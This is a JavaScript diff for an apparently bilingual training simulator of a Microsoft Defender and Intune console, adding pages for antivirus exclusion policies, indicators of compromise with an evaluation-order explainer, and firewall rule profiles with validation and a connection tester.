+A.avNewOk=()=>{const n=val('avN');if(!n){$('mErr2').textContent=L('Informe o nome.','Enter a name.');return}const p={id:uid('avp'),name:n,assign:val('avA'),merge:'no',created:Date.now(),paths:[],exts:[],procs:[]};P6().av.push(p);save();audit(L('Política de exclusões criada','Exclusion policy created'),n);closeModal();location.hash='#defender/excl/'+p.id;toast(L('Política criada.','Policy created.'))};
+function avPolicy(id){
+  const p=P6().av.find(x=>x.id===id);if(!p)return '<p>'+L('Política não encontrada.','Policy not found.')+'</p>';
+  const sec=k=>'<div class="card" style="margin-bottom:12px"><div style="display:flex;justify-content:space-between;gap:10px;flex-wrap:wrap"><div><h2 style="margin:0">'+KT[k]()+'</h2><p class="muted" style="margin:4px 0 10px;font-size:13px">'+KH[k]()+'</p></div><div><button class="btn pri sm" type="button" data-act="xAdd" data-arg="'+p.id+':'+k+'">'+L('Adicionar','Add')+'</button></div></div>'+table([L('Valor','Value'),L('Risco','Risk'),L('Observação','Note'),L('Situação','Status'),''],p[k].map(x=>{const r=risk(k,x.v),ap=Date.now()>=x.at+DELAY;return '<tr><td class="mono">'+esc(x.v)+'</td><td>'+riskPill(r)+'</td><td>'+esc(x.note||'—')+'</td><td>'+(ap?pill('ok',L('Aplicada','Applied')):pill('warn',L('Aplicando…','Applying…')))+'</td><td><button class="btn sm danger" type="button" data-act="xDel" data-arg="'+p.id+':'+k+':'+x.id+'">'+L('Remover','Remove')+'</button></td></tr>'}),L('Nenhuma exclusão.','No exclusions.'))+'</div>';
+  return ph(esc(p.name),L('Atribuída a ','Assigned to ')+esc(grpName(p.assign)),'<a class="btn" href="#defender/excl">'+L('Voltar','Back')+'</a><a class="btn" href="#defender/perf/'+SRV+'">'+L('Ver efeito no servidor','See effect on the server')+'</a>')+
+  '<div class="card" style="margin-bottom:12px"><div class="field" style="max-width:420px;margin:0"><label for="avM">'+L('Mesclar exclusões do administrador local (Defender local admin merge)','Merge local admin exclusions (Defender local admin merge)')+'</label><select id="avM" data-change="avMerge" data-arg="'+p.id+'"><option value="no"'+(p.merge==='no'?' selected':'')+'>'+L('Não configurado (mescla)','Not configured (merges)')+'</option><option value="yes"'+(p.merge==='yes'?' selected':'')+'>'+L('Sim (só a política vale)','Yes (policy only)')+'</option></select></div></div>'+sec('paths')+sec('exts')+sec('procs');
+}
+CH.avMerge=(v,arg)=>{const p=P6().av.find(x=>x.id===arg);if(p){p.merge=v;save();audit(L('Mesclagem de administrador local alterada','Local admin merge changed'),p.name);toast(L('Salvo.','Saved.'))}};
+A.xAdd=arg=>{const [pid,k]=arg.split(':');const ex={paths:'D:\\Dados\\Backup\\staging\\',exts:'bkp',procs:'LabBackupAgent.exe'}[k];
+  openModal(L('Adicionar: ','Add: ')+KT[k](),'<p class="muted" style="margin-top:0">'+KH[k]()+'</p><div class="field"><label for="xV">'+L('Valor *','Value *')+' <small class="muted">('+L('exemplo','example')+': '+esc(ex)+')</small></label><input type="text" id="xV" data-input="xVal" data-arg="'+k+'" autocomplete="off"></div><div id="xRisk" style="margin:6px 0"></div><div class="field"><label for="xN">'+L('Motivo (obrigatório para auditoria)','Reason (required for audit)')+'</label><input type="text" id="xN" placeholder="'+L('Ex.: servidor de arquivos lento por varredura do backup','E.g.: file server slow from backup scanning')+'"></div><label class="ck" id="xAckBox" hidden><input type="checkbox" id="xAck"> '+L('Entendo o risco e quero adicionar mesmo assim','I understand the risk and want to add it anyway')+'</label><div id="xErr" class="err" role="alert"></div>',
+  '<button class="btn" type="button" data-act="closeModal">'+L('Cancelar','Cancel')+'</button><button class="btn pri" type="button" data-act="xAddOk" data-arg="'+arg+'">'+L('Adicionar','Add')+'</button>')};
+IN.xVal=(v,k)=>{const r=risk(k,v);$('xRisk').innerHTML=v.trim()?'<div class="note '+(r.l==='bad'?'bad':r.l==='warn'?'warn':'')+'">'+riskPill(r)+' '+esc(r.m)+'</div>':'';$('xAckBox').hidden=r.l!=='bad'};
+A.xAddOk=arg=>{const [pid,k]=arg.split(':');const p=P6().av.find(x=>x.id===pid);let v=val('xV');if(k==='exts')v=v.replace(/^\./,'');const note=val('xN');
+  if(!v){$('xErr').textContent=L('Informe o valor.','Enter the value.');return}
+  if(!note){$('xErr').textContent=L('Informe o motivo: exclusão sem justificativa não passa em auditoria.','Enter the reason: an exclusion without justification fails an audit.');return}
+  if(p[k].some(x=>norm(x.v)===norm(v))){$('xErr').textContent=L('Esse valor já existe nesta política.','This value already exists in this policy.');return}
+  const r=risk(k,v);if(r.l==='bad'&&!chk('xAck')){$('xErr').textContent=L('Risco alto: marque a confirmação para continuar (ou ajuste o valor).','High risk: tick the confirmation to continue (or adjust the value).');return}
+  p[k].push({id:uid('x'),v,note,at:Date.now()});markPerf();save();audit(L('Exclusão adicionada','Exclusion added'),KT[k]()+': '+v);closeModal();render();
+  toast(L('Exclusão enviada. Aplicando ao dispositivo…','Exclusion sent. Applying to the device…'));
+  setTimeout(()=>{if(location.hash.startsWith('#defender'))render();toast(L('Aplicada. CPU do antivírus no servidor: ','Applied. Antivirus CPU on the server: ')+perfNow().ms+'%')},DELAY+100)};
+A.xDel=arg=>{const [pid,k,id]=arg.split(':');const p=P6().av.find(x=>x.id===pid),x=p&&p[k].find(y=>y.id===id);if(!x)return;confirmBox(L('Remover exclusão','Remove exclusion'),L('A proteção volta a verificar este item. O consumo de CPU pode subir de novo.','Protection will scan this item again. CPU usage may rise again.')+'<br><code>'+esc(x.v)+'</code>',L('Remover','Remove'),'xDelOk',arg,true)};
+A.xDelOk=arg=>{const [pid,k,id]=arg.split(':');const p=P6().av.find(x=>x.id===pid);if(!p)return;const x=p[k].find(y=>y.id===id);p[k]=p[k].filter(y=>y.id!==id);markPerf();save();audit(L('Exclusão removida','Exclusion removed'),x?x.v:'');closeModal();render();toast(L('Removida. Reaplicando ao dispositivo…','Removed. Re-applying to the device…'));setTimeout(()=>{if(location.hash.startsWith('#defender'))render()},DELAY+100)};
+
+/* ---------- indicadores (IoC) ---------- */
+const AC={allow:()=>L('Permitir','Allow'),audit:()=>L('Somente auditar','Audit only'),warn:()=>L('Avisar e permitir ignorar','Warn and allow bypass'),block:()=>L('Bloquear','Block'),blockrem:()=>L('Bloquear e corrigir','Block and remediate')};
+const acPill=a=>a==='allow'?pill('ok',AC[a]()):a==='audit'?pill('info',AC[a]()):a==='warn'?pill('warn',AC[a]()):pill('bad',AC[a]());
+const TY={file:()=>L('Hashes de arquivo','File hashes'),cert:()=>L('Certificados','Certificates'),ip:'IPs',url:'URLs',domain:()=>L('Domínios','Domains')};
+const tyN=t=>typeof TY[t]==='function'?TY[t]():TY[t];
+function ioApplies(i,dev){return (i.scope==='ALL'||(i.scope==='SRV'&&dev===SRV))&&(!i.exp||i.exp>Date.now())}
+function steps(f,dev){
+  const ex=effExcl(dev),P=P6();
+  const exHit=ex.paths.find(p=>pathCovers(p,f.path));
+  const blk=P.ioc.find(i=>i.type==='file'&&i.val.toLowerCase()===f.hash&&['block','blockrem','warn'].includes(i.action)&&ioApplies(i,dev));
+  const alw=P.ioc.find(i=>i.type==='file'&&i.val.toLowerCase()===f.hash&&i.action==='allow'&&ioApplies(i,dev));
+  const S_=[
+    [L('App Control / AppLocker em modo de imposição','App Control / AppLocker enforce mode'),L('Não configurado neste cenário: passa.','Not configured in this scenario: passes.'),null],
+    [L('Exclusão do Microsoft Defender Antivirus','Microsoft Defender Antivirus exclusion'),exHit?L('Coberto por ','Covered by ')+exHit:L('Nenhuma exclusão cobre o arquivo.','No exclusion covers the file.'),exHit?'allow':null],
+    [L('Indicador de arquivo: bloquear ou avisar','File indicator: block or warn'),blk?L('Indicador ','Indicator ')+AC[blk.action]()+' (hash)':L('Nenhum indicador de bloqueio.','No block indicator.'),blk?'block':null],
+    [L('Microsoft Defender SmartScreen','Microsoft Defender SmartScreen'),L('Não se aplica a este arquivo local.','Not applicable to this local file.'),null],
+    [L('Indicador de arquivo: permitir','File indicator: allow'),alw?L('Indicador de permissão (hash)','Allow indicator (hash)'):L('Nenhum indicador de permissão.','No allow indicator.'),alw?'allow':null],
+    [L('Regras ASR, acesso controlado a pastas ou antivírus','ASR rules, controlled folder access or antivirus'),f.det?L('O antivírus detectou o arquivo.','The antivirus detected the file.'):L('Sem detecção.','No detection.'),f.det?'block':null],
+    [L('Nenhuma regra se aplicou','No rule applied'),L('Resultado padrão.','Default result.'),'allow']
+  ];
+  let hit=-1;for(let i=0;i<S_.length;i++){if(S_[i][2]){hit=i;break}}
+  return {S:S_,hit,res:S_[hit][2]};
+}
+function iocPage(){
+  const P=P6(),tab=UI.iocTab||'file';
+  const rows=P.ioc.filter(i=>i.type===tab).map(i=>'<tr><td class="mono" style="word-break:break-all">'+esc(i.val)+(i.name&&i.name!==i.val?'<br><small class="muted">'+esc(i.name)+'</small>':'')+'</td><td>'+acPill(i.action)+'</td><td>'+esc(grpName(i.scope))+'</td><td>'+(i.exp?fmtDay(i.exp):L('Nunca','Never'))+'</td><td>'+esc(i.desc||'—')+'</td><td><button class="btn sm danger" type="button" data-act="iDel" data-arg="'+i.id+'">'+L('Remover','Remove')+'</button></td></tr>');
+  const f=SAMPLES.find(x=>x.id===P.ev.f)||SAMPLES[0],dv=P.ev.d==='SRV'?SRV:'ntb',r=steps(f,dv);
+  const evalBox='<div class="card" style="margin-top:14px"><h2 style="margin-top:0">'+L('Como o Defender decide (ordem de avaliação)','How Defender decides (evaluation order)')+'</h2><p class="muted" style="margin-top:0">'+L('A avaliação para na primeira condição que se aplica. Repare que uma exclusão do antivírus vence um indicador de bloqueio.','Evaluation stops at the first condition that applies. Note that an antivirus exclusion beats a block indicator.')+'</p>'+
+    '<div class="row2"><div class="field"><label for="evF">'+L('Arquivo','File')+'</label><select id="evF" data-change="evSet" data-arg="f">'+SAMPLES.map(s=>'<option value="'+s.id+'"'+(s.id===f.id?' selected':'')+'>'+esc(s.name)+' — '+esc(s.note)+'</option>').join('')+'</select></div><div class="field"><label for="evD">'+L('Dispositivo','Device')+'</label><select id="evD" data-change="evSet" data-arg="d"><option value="SRV"'+(P.ev.d==='SRV'?' selected':'')+'>LAB-SRV-ARQ01</option><option value="NTB"'+(P.ev.d==='NTB'?' selected':'')+'>'+L('Notebook comum','Regular laptop')+'</option></select></div></div>'+
+    '<dl class="kv"><dt>'+L('Caminho','Path')+'</dt><dd class="mono">'+esc(f.path)+'</dd><dt>SHA-256</dt><dd class="mono" style="word-break:break-all">'+f.hash+'</dd></dl>'+
+    table(['#',L('Verificação','Check'),L('Situação','Situation'),L('Resultado','Result')],r.S.map((s,i)=>'<tr'+(i===r.hit?' style="background:var(--pri-soft)"':'')+'><td>'+(i+1)+'</td><td>'+s[0]+'</td><td>'+esc(s[1])+'</td><td>'+(i===r.hit?(s[2]==='allow'?pill('ok',L('PERMITIDO','ALLOWED')):pill('bad',L('BLOQUEADO','BLOCKED'))):'<span class="muted">'+(i<r.hit?L('passa','pass'):'—')+'</span>')+'</td></tr>'))+
+    '<div class="btns" style="margin-top:10px">'+(r.res==='block'&&f.det&&!P.ioc.some(i=>i.val.toLowerCase()===f.hash)?'<button class="btn" type="button" data-act="iAdd" data-arg="file:allow:'+f.id+'">'+L('Criar indicador de permissão para este hash','Create allow indicator for this hash')+'</button>':'')+'</div></div>';
+  return ph(L('Indicadores (IoC)','Indicators (IoC)'),L('Permitir, auditar, avisar ou bloquear arquivos, certificados, IPs, URLs e domínios. Na vida real: Configurações > Pontos de extremidade > Indicadores.','Allow, audit, warn or block files, certificates, IPs, URLs and domains. In real life: Settings > Endpoints > Indicators.'),'<button class="btn pri" type="button" data-act="iAdd" data-arg="'+tab+'">'+L('Adicionar indicador','Add indicator')+'</button>')+
+  '<div class="note" style="margin-bottom:14px">'+L('<b>Quando usar:</b> falso positivo (indicador de <i>permissão</i> por hash) ou ameaça conhecida (<i>bloqueio</i>). Indicador de permissão trata o bloqueio; o consumo de CPU do antivírus é tratado com <b>exclusão</b>. Bloqueios podem levar de 15 minutos a cerca de 2 horas para valer. Arquivos: executáveis PE (.exe, .dll).','<b>When to use:</b> false positive (<i>allow</i> indicator by hash) or known threat (<i>block</i>). An allow indicator handles the block; antivirus CPU usage is handled with an <b>exclusion</b>. Blocks can take 15 minutes to about 2 hours. Files: PE executables (.exe, .dll).')+'</div>'+
+  '<div class="tabs">'+['file','cert','ip','url','domain'].map(t=>'<button class="tab '+(tab===t?'on':'')+'" type="button" data-act="iTab" data-arg="'+t+'">'+tyN(t)+' ('+P.ioc.filter(i=>i.type===t).length+')</button>').join('')+'</div>'+
+  table([L('Indicador','Indicator'),L('Ação','Action'),L('Escopo','Scope'),L('Expira','Expires'),L('Descrição','Description'),''],rows,L('Nenhum indicador deste tipo.','No indicators of this type.'))+evalBox;
+}
+A.iTab=t=>{UI.iocTab=t;render()};
+CH.evSet=(v,arg)=>{P6().ev[arg]=v;save();render()};
+A.iDel=id=>confirmBox(L('Remover indicador','Remove indicator'),L('O arquivo, certificado ou endereço volta ao tratamento padrão.','The file, certificate or address goes back to default handling.'),L('Remover','Remove'),'iDelOk',id,true);
+A.iDelOk=id=>{const P=P6(),i=P.ioc.find(x=>x.id===id);P.ioc=P.ioc.filter(x=>x.id!==id);save();audit(L('Indicador removido','Indicator removed'),i?i.val:'');closeModal();render();toast(L('Indicador removido.','Indicator removed.'))};
+A.iAdd=arg=>{const [t0,a0,fid]=String(arg).split(':');const t=t0||'file',f=SAMPLES.find(x=>x.id===fid);
+  openModal(L('Adicionar indicador','Add indicator'),'<div class="row2"><div class="field"><label for="iT">'+L('Tipo','Type')+'</label><select id="iT">'+['file','cert','ip','url','domain'].map(x=>'<option value="'+x+'"'+(x===t?' selected':'')+'>'+tyN(x)+'</option>').join('')+'</select></div><div class="field"><label for="iA">'+L('Ação','Action')+'</label><select id="iA">'+Object.keys(AC).map(x=>'<option value="'+x+'"'+(x===(a0||'block')?' selected':'')+'>'+AC[x]()+'</option>').join('')+'</select></div></div><div class="field"><label for="iV">'+L('Valor *','Value *')+' <small class="muted">('+L('hash SHA-256/SHA-1/MD5, IP, URL ou domínio','SHA-256/SHA-1/MD5 hash, IP, URL or domain')+')</small></label><input type="text" id="iV" value="'+esc(f?f.hash:'')+'" autocomplete="off"></div><div class="row2"><div class="field"><label for="iS">'+L('Escopo (grupo de dispositivos)','Scope (device group)')+'</label><select id="iS"><option value="ALL">'+grpName('ALL')+'</option><option value="SRV">'+grpName('SRV')+'</option></select></div><div class="field"><label for="iE">'+L('Expira em (dias, vazio = nunca)','Expires in (days, empty = never)')+'</label><input type="number" id="iE" min="1" max="365"></div></div><div class="field"><label for="iD">'+L('Descrição *','Description *')+'</label><input type="text" id="iD" value="'+esc(f?L('Falso positivo confirmado: ','Confirmed false positive: ')+f.name:'')+'"></div><div id="mErr2" class="err" role="alert"></div>',
+  '<button class="btn" type="button" data-act="closeModal">'+L('Cancelar','Cancel')+'</button><button class="btn pri" type="button" data-act="iAddOk">'+L('Salvar','Save')+'</button>')};
+A.iAddOk=()=>{const t=val('iT'),a=val('iA'),v=val('iV'),d=val('iD'),e=parseInt(val('iE'),10);const er=m=>{$('mErr2').textContent=m};
+  if(!v)return er(L('Informe o valor.','Enter the value.'));if(!d)return er(L('Informe a descrição.','Enter a description.'));
+  if(t==='file'&&!/^([a-f0-9]{32}|[a-f0-9]{40}|[a-f0-9]{64})$/i.test(v))return er(L('Hash inválido: use MD5 (32), SHA-1 (40) ou SHA-256 (64) em hexadecimal.','Invalid hash: use MD5 (32), SHA-1 (40) or SHA-256 (64) hex.'));
+  if(t==='ip'&&!/^((25[0-5]|2[0-4]\d|1?\d?\d)\.){3}(25[0-5]|2[0-4]\d|1?\d?\d)$/.test(v))return er(L('IP inválido.','Invalid IP.'));
+  if(t==='domain'&&!/^[a-z0-9.-]+\.[a-z]{2,}$/i.test(v))return er(L('Domínio inválido.','Invalid domain.'));
+  if(t==='url'&&!/^https?:\/\/\S+$/i.test(v))return er(L('URL inválida (comece com http:// ou https://).','Invalid URL (start with http:// or https://).'));
+  if(a==='blockrem'&&!['file','cert'].includes(t))return er(L('"Bloquear e corrigir" só existe para arquivos e certificados.','"Block and remediate" exists only for files and certificates.'));
+  const P=P6();if(P.ioc.some(i=>i.type===t&&i.val.toLowerCase()===v.toLowerCase()))return er(L('Já existe indicador para este valor.','An indicator already exists for this value.'));
+  P.ioc.push({id:uid('i'),type:t,val:v,name:(SAMPLES.find(s=>s.hash===v.toLowerCase())||{}).name||v,action:a,scope:val('iS'),exp:e>0?Date.now()+e*DAY:null,desc:d,alert:['block','blockrem'].includes(a),at:Date.now()});
+  save();audit(L('Indicador criado','Indicator created'),AC[a]()+' · '+v);closeModal();UI.iocTab=t;render();toast(L('Indicador salvo. Pode levar de 15 minutos a 2 horas para valer.','Indicator saved. It can take 15 minutes to 2 hours to take effect.'))};
+
+/* ---------- firewall ---------- */
+const okPorts=s=>!s||s.split(',').every(x=>{x=x.trim();const m=/^(\d{1,5})(?:-(\d{1,5}))?$/.exec(x);if(!m)return false;const a=+m[1],b=m[2]?+m[2]:a;return a>=1&&b<=65535&&a<=b});
+const ip2n=s=>s.split('.').reduce((a,b)=>a*256+(+b),0);
+const okIp=x=>{x=x.trim();const m=/^((?:\d{1,3}\.){3}\d{1,3})(?:\/(\d{1,2}))?$/.exec(x);if(!m)return false;if(m[1].split('.').some(o=>+o>255))return false;return m[2]===undefined||+m[2]<=32};
+const okAddr=s=>!s||s.split(',').every(okIp);
+function okRule(r){const e=[];if(!r.name)e.push(L('nome vazio','empty name'));if(!okPorts(r.lport))e.push(L('porta local inválida','invalid local port'));if(!okPorts(r.rport))e.push(L('porta remota inválida','invalid remote port'));if(!okAddr(r.raddr))e.push(L('endereço remoto inválido','invalid remote address'));if(r.proto==='any'&&(r.lport||r.rport))e.push(L('porta exige protocolo TCP ou UDP','port requires TCP or UDP'));return e}
+function inAddr(ip,s){if(!s)return true;return s.split(',').some(x=>{x=x.trim();const [b,c]=x.split('/');const bits=c===undefined?32:+c,m=bits===0?0:(~0<<(32-bits))>>>0;return ((ip2n(ip)&m)>>>0)===((ip2n(b)&m)>>>0)})}
+function inPort(p,s){if(!s)return true;return s.split(',').some(x=>{const [a,b]=x.trim().split('-');return p>=+a&&p<=(b?+b:+a)})}
+function fwTest(pr,t){const m=pr.rules.filter(r=>r.on&&r.dir===t.dir&&(r.proto==='any'||r.proto===t.proto)&&inPort(t.port,t.dir==='in'?r.lport:r.rport)&&inAddr(t.ip,r.raddr));const b=m.filter(r=>r.action==='block'),a=m.filter(r=>r.action==='allow');
+  if(b.length)return {v:'block',why:L('Regra de bloqueio: ','Block rule: ')+b.map(r=>r.name).join('; ')+(a.length?' ('+L('o bloqueio prevalece sobre a permissão','block overrides allow')+')':'')};
+  if(a.length)return {v:'allow',why:L('Regra de permissão: ','Allow rule: ')+a.map(r=>r.name).join('; ')};
+  return t.dir==='in'?{v:'block',why:L('Nenhuma regra: entrada é bloqueada por padrão.','No rule: inbound is blocked by default.')}:{v:'allow',why:L('Nenhuma regra: saída é permitida por padrão.','No rule: outbound is allowed by default.')};
+}
+const stPill=s=>s==='ok'?pill('ok',L('Sucesso','Succeeded')):s==='fail'?pill('bad',L('Falhou','Failed')):pill('warn',L('Aplicando…','Applying…'));
+function fwList(){
+  return ph(L('Firewall','Firewall'),L('Como no Intune: Segurança de ponto de extremidade > Firewall > "Regras do Firewall do Windows".','Like Intune: Endpoint security > Firewall > "Windows Firewall rules".'),'<button class="btn pri" type="button" data-act="fwNew">'+L('Novo perfil','New profile')+'</button>')+
+  '<div class="note" style="margin-bottom:14px">'+L('<b>Limites reais:</b> cada perfil aceita até 150 regras. Se uma única regra falhar ao aplicar, <b>todas</b> as regras do perfil são reportadas como falhas, e o Intune não diz qual regra falhou.','<b>Real limits:</b> each profile supports up to 150 rules. If a single rule fails to apply, <b>all</b> rules in the profile are reported failed, and Intune cannot tell which rule failed.')+'</div>'+
+  table([L('Perfil','Profile'),L('Atribuído a','Assigned to'),L('Regras','Rules'),L('Status','Status')],P6().fw.map(p=>'<tr class="click" data-act="go" data-arg="defender/fw/'+p.id+'"><td><b>'+esc(p.name)+'</b></td><td>'+esc(grpName(p.assign))+'</td><td>'+p.rules.length+' / 150</td><td>'+stPill(p.st.s)+'</td></tr>'));
+}
+A.fwNew=()=>openModal(L('Novo perfil de firewall','New firewall profile'),'<div class="field"><label for="fwN">'+L('Nome *','Name *')+'</label><input type="text" id="fwN" placeholder="FW · …"></div><div class="field"><label for="fwA">'+L('Atribuir a','Assign to')+'</label><select id="fwA"><option value="SRV">'+grpName('SRV')+'</option><option value="ALL">'+grpName('ALL')+'</option></select></div><div id="mErr2" class="err" role="alert"></div>','<button class="btn" type="button" data-act="closeModal">'+L('Cancelar','Cancel')+'</button><button class="btn pri" type="button" data-act="fwNewOk">'+L('Criar','Create')+'</button>');
+A.fwNewOk=()=>{const n=val('fwN');if(!n){$('mErr2').textContent=L('Informe o nome.','Enter a name.');return}const p={id:uid('fw'),name:n,assign:val('fwA'),st:{s:'ok',at:Date.now()},rules:[]};P6().fw.push(p);save();audit(L('Perfil de firewall criado','Firewall profile created'),n);closeModal();location.hash='#defender/fw/'+p.id;toast(L('Perfil criado.','Profile created.'))};
+const T=UI.fwT=UI.fwT||{dir:'in',proto:'tcp',port:'445',ip:'10.20.1.10'};
+function fwProfile(id){
+  const p=P6().fw.find(x=>x.id===id);if(!p)return '<p>'+L('Perfil não encontrado.','Profile not found.')+'</p>';
+  const bad=p.rules.filter(r=>okRule(r).length);
+  const rows=p.rules.map(r=>{const e=okRule(r);return '<tr><td><b>'+esc(r.name)+'</b>'+(e.length?'<br><small style="color:var(--bad)">'+esc(e.join('; '))+'</small>':'')+'</td><td>'+(r.dir==='in'?L('Entrada','Inbound'):L('Saída','Outbound'))+'</td><td>'+(r.action==='allow'?pill('ok',L('Permitir','Allow')):pill('bad',L('Bloquear','Block')))+'</td><td>'+r.proto.toUpperCase()+'</td><td class="mono">'+esc((r.dir==='in'?r.lport:r.rport)||L('qualquer','any'))+'</td><td class="mono">'+esc(r.raddr||L('qualquer','any'))+'</td><td>'+(r.on?pill('ok',L('Sim','Yes')):pill('mute',L('Não','No')))+'</td><td><button class="btn sm" type="button" data-act="fwRule" data-arg="'+p.id+':'+r.id+'">'+L('Editar','Edit')+'</button> <button class="btn sm danger" type="button" data-act="fwRuleDel" data-arg="'+p.id+':'+r.id+'">'+L('Remover','Remove')+'</button></td></tr>'});
+  const tr=fwTest(p,T);
+  return ph(esc(p.name),L('Atribuído a ','Assigned to ')+esc(grpName(p.assign))+' · '+p.rules.length+' / 150 '+L('regras','rules'),'<a class="btn" href="#defender/fw">'+L('Voltar','Back')+'</a><button class="btn" type="button" data-act="fwRule" data-arg="'+p.id+':">'+L('Adicionar regra','Add rule')+'</button><button class="btn pri" type="button" data-act="fwApply" data-arg="'+p.id+'">'+L('Aplicar ao dispositivo','Apply to device')+'</button>')+
+  '<div class="note '+(p.st.s==='fail'?'bad':'')+'" style="margin-bottom:12px">'+L('Status da implantação: ','Deployment status: ')+stPill(p.st.s)+(p.st.s==='fail'?' — '+L('o perfil inteiro falhou (','the whole profile failed (')+p.rules.length+'/'+p.rules.length+' '+L('regras)','rules)')+'. '+(bad.length?L('Procure a regra com erro marcada em vermelho abaixo, corrija e aplique de novo.','Look for the rule with an error marked in red below, fix it and apply again.'):L('Aplique de novo.','Apply again.')):'')+'</div>'+
+  table([L('Regra','Rule'),L('Direção','Direction'),L('Ação','Action'),L('Protocolo','Protocol'),L('Porta','Port'),L('Endereço remoto','Remote address'),L('Ativa','On'),''],rows,L('Nenhuma regra.','No rules.'))+
+  '<div class="card" style="margin-top:14px"><h2 style="margin-top:0">'+L('Testar uma conexão neste perfil','Test a connection against this profile')+'</h2><div class="row2"><div class="field"><label for="tD">'+L('Direção','Direction')+'</label><select id="tD" data-change="fwT" data-arg="dir"><option value="in"'+(T.dir==='in'?' selected':'')+'>'+L('Entrada','Inbound')+'</option><option value="out"'+(T.dir==='out'?' selected':'')+'>'+L('Saída','Outbound')+'</option></select></div><div class="field"><label for="tP">'+L('Protocolo','Protocol')+'</label><select id="tP" data-change="fwT" data-arg="proto"><option value="tcp"'+(T.proto==='tcp'?' selected':'')+'>TCP</option><option value="udp"'+(T.proto==='udp'?' selected':'')+'>UDP</option></select></div></div><div class="row2"><div class="field"><label for="tO">'+L('Porta','Port')+'</label><input type="number" id="tO" min="1" max="65535" value="'+esc(T.port)+'" data-change="fwT" data-arg="port"></div><div class="field"><label for="tI">'+L('IP remoto','Remote IP')+'</label><input type="text" id="tI" value="'+esc(T.ip)+'" data-change="fwT" data-arg="ip"></div></div><div class="note '+(tr.v==='block'?'bad':'')+'">'+(tr.v==='block'?pill('bad',L('BLOQUEADO','BLOCKED')):pill('ok',L('PERMITIDO','ALLOWED')))+' '+esc(tr.why)+'</div></div>';
+}
+CH.fwT=(v,arg)=>{UI.fwT[arg]=v;render()};
+A.fwRule=arg=>{const [pid,rid]=arg.split(':');const p=P6().fw.find(x=>x.id===pid),r=(p.rules.find(x=>x.id===rid))||{name:'',dir:'in',action:'allow',proto:'tcp',lport:'',rport:'',raddr:'',app:'',on:true};
+  openModal(rid?L('Editar regra','Edit rule'):L('Nova regra','New rule'),'<div class="field"><label for="rN">'+L('Nome *','Name *')+'</label><input type="text" id="rN" value="'+esc(r.name)+'"></div><div class="row2"><div class="field"><label for="rD">'+L('Direção','Direction')+'</label><select id="rD"><option value="in"'+(r.dir==='in'?' selected':'')+'>'+L('Entrada','Inbound')+'</option><option value="out"'+(r.dir==='out'?' selected':'')+'>'+L('Saída','Outbound')+'</option></select></div><div class="field"><label for="rA">'+L('Ação','Action')+'</label><select id="rA"><option value="allow"'+(r.action==='allow'?' selected':'')+'>'+L('Permitir','Allow')+'</option><option value="block"'+(r.action==='block'?' selected':'')+'>'+L('Bloquear','Block')+'</option></select></div></div><div class="row2"><div class="field"><label for="rP">'+L('Protocolo','Protocol')+'</label><select id="rP"><option value="tcp"'+(r.proto==='tcp'?' selected':'')+'>TCP</option><option value="udp"'+(r.proto==='udp'?' selected':'')+'>UDP</option><option value="any"'+(r.proto==='any'?' selected':'')+'>'+L('Qualquer','Any')+'</option></select></div><div class="field"><label for="rL">'+L('Porta (local na entrada, remota na saída)','Port (local inbound, remote outbound)')+'</label><input type="text" id="rL" value="'+esc(r.dir==='in'?r.lport:r.rport)+'" placeholder="445, 8000-8100"></div></div><div class="field"><label for="rR">'+L('Endereço remoto (IP ou CIDR, separados por vírgula)','Remote address (IP or CIDR, comma-separated)')+'</label><input type="text" id="rR" value="'+esc(r.raddr)+'" placeholder="10.20.0.0/16"></div><label class="ck"><input type="checkbox" id="rO"'+(r.on?' checked':'')+'> '+L('Regra ativa','Rule enabled')+'</label><div id="mErr2" class="err" role="alert"></div>',
+  '<button class="btn" type="button" data-act="closeModal">'+L('Cancelar','Cancel')+'</button><button class="btn pri" type="button" data-act="fwRuleOk" data-arg="'+arg+'">'+L('Salvar','Save')+'</button>')};
+A.fwRuleOk=arg=>{const [pid,rid]=arg.split(':');const p=P6().fw.find(x=>x.id===pid);if(!rid&&p.rules.length>=150){$('mErr2').textContent=L('Limite de 150 regras por perfil. Crie outro perfil.','150-rule limit per profile. Create another profile.');return}
+  const dir=val('rD'),port=val('rL');const r={id:rid||uid('r'),name:val('rN'),dir,action:val('rA'),proto:val('rP'),lport:dir==='in'?port:'',rport:dir==='out'?port:'',raddr:val('rR'),app:'',on:chk('rO')};
+  const e=okRule(r);if(e.length&&!window.__fwLoose){$('mErr2').textContent=L('Corrija: ','Fix: ')+e.join('; ');return}
+  if(rid){const i=p.rules.findIndex(x=>x.id===rid);p.rules[i]=r}else p.rules.push(r);p.st={s:p.st.s,at:p.st.at};save();audit(L('Regra de firewall salva','Firewall rule saved'),p.name+' · '+r.name);closeModal();render();toast(L('Regra salva. Aplique ao dispositivo para valer.','Rule saved. Apply to the device to take effect.'))};
+A.fwRuleDel=arg=>{const [pid,rid]=arg.split(':');const p=P6().fw.find(x=>x.id===pid),r=p.rules.find(x=>x.id===rid);confirmBox(L('Remover regra','Remove rule'),esc(r?r.name:''),L('Remover','Remove'),'fwRuleDelOk',arg,true)};
+A.fwRuleDelOk=arg=>{const [pid,rid]=arg.split(':');const p=P6().fw.find(x=>x.id===pid);p.rules=p.rules.filter(x=>x.id!==rid);save();audit(L('Regra de firewall removida','Firewall rule removed'),p.name);closeModal();render();toast(L('Regra removida.','Rule removed.'))};
+A.fwApply=id=>{const p=P6().fw.find(x=>x.id===id);p.st={s:'pending',at:Date.now()};save();render();setTimeout(()=>{const bad=p.rules.some(r=>okRule(r).length);p.st={s:bad?'fail':'ok',at:Date.now()};save();audit(L('Perfil de firewall aplicado','Firewall profile applied'),p.name+' · '+(bad?'falhou':'sucesso'));if(location.hash==='#defender/fw/'+id||location.hash==='#defender/fw')render();toast(bad?L('Falhou: uma regra inválida derrubou o perfil inteiro.','Failed: one invalid rule failed the whole profile.'):L('Perfil aplicado com sucesso.','Profile applied successfully.'))},1400)};
+
+/* ---------- ganchos ---------- */
+const _r=render;render=function(){ens6();_r.apply(this,arguments)};
+window.V2X6={chart,load,perfNow,effExcl,pathCovers,SRV,SAMPLES,P6,srvDev,DELAY};
+render();
+})();
+
+</script>
+<script>
+/* ===== v2.6 · Defender: caça avançada (KQL), pesquisa de entidades e analisador de desempenho do antivírus ===== */
+(function(){
+const X6=window.V2X6,SRVN='LAB-SRV-ARQ01';
+const TS={ms:1,s:1000,m:60000,h:3600000,d:86400000};
+
+/* ---------- dados fictícios determinísticos ---------- */
+const SCH={
+  DeviceInfo:['Timestamp','DeviceName','OSPlatform','OSVersion','PublicIP','OnboardingStatus'],
